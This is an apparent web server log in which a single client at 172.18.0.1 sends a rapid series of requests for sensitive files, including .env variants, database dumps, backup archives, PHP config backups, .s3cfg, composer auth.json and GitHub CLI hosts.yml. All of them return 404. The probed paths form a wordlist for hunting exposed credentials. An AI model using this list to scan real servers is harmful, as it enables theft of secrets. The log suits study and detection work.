+[2026-12-09 03:13:41.143] [INFO] [RestApi] GET /laravel/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.148] [INFO] [SessionAuth] GET /app/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.148] [INFO] [RestApi] GET /app/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.152] [INFO] [SessionAuth] GET /public/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.153] [INFO] [RestApi] GET /public/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.154] [INFO] [SessionAuth] GET /var/www/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.154] [INFO] [RestApi] GET /var/www/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.154] [INFO] [SessionAuth] GET /var/www/html/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.154] [INFO] [SessionAuth] GET /htdocs/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.155] [INFO] [RestApi] GET /htdocs/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.154] [INFO] [RestApi] GET /var/www/html/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.156] [INFO] [SessionAuth] GET /www/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.156] [INFO] [RestApi] GET /www/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.156] [INFO] [SessionAuth] GET /public_html/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.157] [INFO] [RestApi] GET /public_html/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.161] [INFO] [SessionAuth] GET /dev/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.161] [INFO] [RestApi] GET /dev/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.166] [INFO] [SessionAuth] GET /test/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.166] [INFO] [RestApi] GET /test/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.167] [INFO] [SessionAuth] GET /wp/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.167] [INFO] [RestApi] GET /wp/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.168] [INFO] [SessionAuth] GET /demo/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.168] [INFO] [SessionAuth] GET /wordpress/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.168] [INFO] [RestApi] GET /demo/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.169] [INFO] [RestApi] GET /wordpress/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.170] [INFO] [SessionAuth] GET /storage/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.170] [INFO] [SessionAuth] GET /config/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.170] [INFO] [RestApi] GET /config/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.170] [INFO] [RestApi] GET /storage/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.175] [INFO] [SessionAuth] GET /.env.dev from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.175] [INFO] [RestApi] GET /.env.dev [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.179] [INFO] [SessionAuth] GET /.env.test from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.179] [INFO] [RestApi] GET /.env.test [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.181] [INFO] [SessionAuth] GET /.env.testing from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.181] [INFO] [RestApi] GET /.env.testing [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.181] [INFO] [SessionAuth] GET /.env.staging from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.181] [INFO] [RestApi] GET /.env.staging [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.182] [INFO] [SessionAuth] GET /.env.old from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.183] [INFO] [RestApi] GET /.env.old [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.183] [INFO] [SessionAuth] GET /.env.orig from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.184] [INFO] [SessionAuth] GET /.env.txt from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.184] [INFO] [RestApi] GET /.env.orig [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.184] [INFO] [RestApi] GET /.env.txt [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.188] [INFO] [SessionAuth] GET /.env.swp from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.188] [INFO] [RestApi] GET /.env.swp [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.192] [INFO] [SessionAuth] GET /.env.production.local from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.192] [INFO] [RestApi] GET /.env.production.local [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.194] [INFO] [SessionAuth] GET /env.json from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.194] [INFO] [RestApi] GET /env.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.195] [INFO] [SessionAuth] GET /.env.development.local from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.195] [INFO] [RestApi] GET /.env.development.local [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.196] [INFO] [SessionAuth] GET /app/env.js from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.196] [INFO] [RestApi] GET /app/env.js [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.197] [INFO] [SessionAuth] GET /config.js from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.197] [INFO] [RestApi] GET /config.js [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.197] [INFO] [SessionAuth] GET /env.js from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.198] [INFO] [RestApi] GET /env.js [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.201] [INFO] [SessionAuth] GET /settings.js from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.201] [INFO] [RestApi] GET /settings.js [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.205] [INFO] [SessionAuth] GET /js/config.js from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.205] [INFO] [RestApi] GET /js/config.js [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.207] [INFO] [SessionAuth] GET /assets/env.js from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.208] [INFO] [RestApi] GET /assets/env.js [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.208] [INFO] [SessionAuth] GET /js/env.js from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.208] [INFO] [RestApi] GET /js/env.js [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.209] [INFO] [SessionAuth] GET /js/settings.js from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.209] [INFO] [RestApi] GET /js/settings.js [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.210] [INFO] [SessionAuth] GET /static/config.js from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.210] [INFO] [RestApi] GET /static/config.js [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.210] [INFO] [SessionAuth] GET /static/env.js from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.211] [INFO] [RestApi] GET /static/env.js [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.214] [INFO] [SessionAuth] GET /assets/config.js from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.215] [INFO] [RestApi] GET /assets/config.js [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.218] [INFO] [SessionAuth] GET /app/config.js from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.218] [INFO] [RestApi] GET /app/config.js [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.220] [INFO] [SessionAuth] GET /config/env.js from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.220] [INFO] [RestApi] GET /config/env.js [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.221] [INFO] [SessionAuth] GET /config/config.js from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.221] [INFO] [RestApi] GET /config/config.js [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.223] [INFO] [SessionAuth] GET /backup.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.223] [INFO] [RestApi] GET /backup.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.224] [INFO] [SessionAuth] GET /www.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.224] [INFO] [RestApi] GET /www.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.224] [INFO] [SessionAuth] GET /website.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.224] [INFO] [RestApi] GET /website.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.227] [INFO] [SessionAuth] GET /site.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.227] [INFO] [RestApi] GET /site.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.231] [INFO] [SessionAuth] GET /web.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.231] [INFO] [RestApi] GET /web.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.234] [INFO] [SessionAuth] GET /public_html.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.234] [INFO] [RestApi] GET /public_html.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.235] [INFO] [SessionAuth] GET /html.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.235] [INFO] [RestApi] GET /html.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.236] [INFO] [SessionAuth] GET /htdocs.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.236] [INFO] [RestApi] GET /htdocs.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.237] [INFO] [SessionAuth] GET /wp.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.237] [INFO] [RestApi] GET /wp.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.237] [INFO] [SessionAuth] GET /wordpress.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.237] [INFO] [RestApi] GET /wordpress.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.241] [INFO] [SessionAuth] GET /wp-content.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.241] [INFO] [RestApi] GET /wp-content.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.244] [INFO] [SessionAuth] GET /uploads.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.244] [INFO] [RestApi] GET /uploads.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.247] [INFO] [SessionAuth] GET /db.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.247] [INFO] [RestApi] GET /db.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.248] [INFO] [SessionAuth] GET /archive.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.248] [INFO] [RestApi] GET /archive.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.249] [INFO] [SessionAuth] GET /app.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.250] [INFO] [RestApi] GET /app.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.251] [INFO] [SessionAuth] GET /backup.tar.gz from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.251] [INFO] [RestApi] GET /backup.tar.gz [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.251] [INFO] [SessionAuth] GET /backup.tar from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.251] [INFO] [RestApi] GET /backup.tar [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.254] [INFO] [SessionAuth] GET /backup.rar from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.254] [INFO] [RestApi] GET /backup.rar [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.257] [INFO] [SessionAuth] GET /backup.7z from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.257] [INFO] [RestApi] GET /backup.7z [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.261] [INFO] [SessionAuth] GET /db.tar.gz from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.261] [INFO] [RestApi] GET /db.tar.gz [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.261] [INFO] [SessionAuth] GET /backups/backup.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.261] [INFO] [RestApi] GET /backups/backup.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.262] [INFO] [SessionAuth] GET /backup/backup.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.262] [INFO] [RestApi] GET /backup/backup.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.264] [INFO] [SessionAuth] GET /bak/backup.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.264] [INFO] [RestApi] GET /bak/backup.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.264] [INFO] [SessionAuth] GET /old/backup.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.264] [INFO] [RestApi] GET /old/backup.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.267] [INFO] [SessionAuth] GET /tmp/backup.zip from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.267] [INFO] [RestApi] GET /tmp/backup.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.272] [INFO] [SessionAuth] GET /dump.sql from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.272] [INFO] [RestApi] GET /dump.sql [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.276] [INFO] [SessionAuth] GET /db.sql from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.276] [INFO] [SessionAuth] GET /database.sql from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.276] [INFO] [RestApi] GET /db.sql [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.276] [INFO] [RestApi] GET /database.sql [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.277] [INFO] [SessionAuth] GET /backup.sql from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.278] [INFO] [RestApi] GET /backup.sql [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.280] [INFO] [SessionAuth] GET /backups/db.sql from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.280] [INFO] [RestApi] GET /backups/db.sql [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.283] [INFO] [SessionAuth] GET /backup/db.sql from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.283] [INFO] [RestApi] GET /backup/db.sql [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.283] [INFO] [SessionAuth] GET /index.php.bak from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.283] [INFO] [RestApi] GET /index.php.bak [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.285] [INFO] [SessionAuth] GET /index.php.save from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.285] [INFO] [RestApi] GET /index.php.save [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.289] [INFO] [SessionAuth] GET /index.php.old from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.289] [INFO] [RestApi] GET /index.php.old [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.289] [INFO] [SessionAuth] GET /index.php.orig from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.289] [INFO] [RestApi] GET /index.php.orig [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.290] [INFO] [SessionAuth] GET /index.php.txt from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.290] [INFO] [RestApi] GET /index.php.txt [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.293] [INFO] [SessionAuth] GET /.index.php.swp from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.293] [INFO] [RestApi] GET /.index.php.swp [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.296] [INFO] [SessionAuth] GET /config.php.save from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.296] [INFO] [SessionAuth] GET /config.php.old from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.296] [INFO] [RestApi] GET /config.php.save [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.296] [INFO] [RestApi] GET /config.php.old [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.298] [INFO] [SessionAuth] GET /config.php.orig from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.298] [INFO] [RestApi] GET /config.php.orig [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.302] [INFO] [SessionAuth] GET /config.php.txt from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.302] [INFO] [RestApi] GET /config.php.txt [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.302] [INFO] [SessionAuth] GET /.config.php.swp from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.303] [INFO] [RestApi] GET /.config.php.swp [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.303] [INFO] [SessionAuth] GET /functions.php.bak from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.303] [INFO] [RestApi] GET /functions.php.bak [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.306] [INFO] [SessionAuth] GET /database.php.bak from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.306] [INFO] [RestApi] GET /database.php.bak [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.309] [INFO] [SessionAuth] GET /db.php.bak from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.309] [INFO] [RestApi] GET /db.php.bak [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.310] [INFO] [SessionAuth] GET /settings.php.bak from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.310] [INFO] [RestApi] GET /settings.php.bak [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.311] [INFO] [SessionAuth] GET /config.inc.php.bak from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.311] [INFO] [RestApi] GET /config.inc.php.bak [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.315] [INFO] [SessionAuth] GET /index.php~ from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.316] [INFO] [SessionAuth] GET /config.php~ from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.316] [INFO] [RestApi] GET /config.php~ [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.316] [INFO] [RestApi] GET /index.php~ [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.317] [INFO] [SessionAuth] GET /config.php.bak from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.317] [INFO] [RestApi] GET /config.php.bak [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.319] [INFO] [SessionAuth] GET /wp-config.php.bak from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.319] [INFO] [RestApi] GET /wp-config.php.bak [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.323] [INFO] [SessionAuth] GET /wp-config.php~ from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.324] [INFO] [RestApi] GET /wp-config.php~ [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.325] [INFO] [SessionAuth] GET /configuration.php.bak from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.325] [INFO] [RestApi] GET /configuration.php.bak [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.326] [INFO] [SessionAuth] GET /.s3cfg from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.327] [INFO] [RestApi] GET /.s3cfg [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.329] [INFO] [SessionAuth] GET /auth.json from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.329] [INFO] [RestApi] GET /auth.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.330] [INFO] [SessionAuth] GET /.config/composer/auth.json from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.330] [INFO] [SessionAuth] GET /.composer/auth.json from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.330] [INFO] [RestApi] GET /.config/composer/auth.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.331] [INFO] [RestApi] GET /.composer/auth.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.332] [INFO] [SessionAuth] GET /.config/gh/hosts.yml from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.333] [INFO] [RestApi] GET /.config/gh/hosts.yml [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
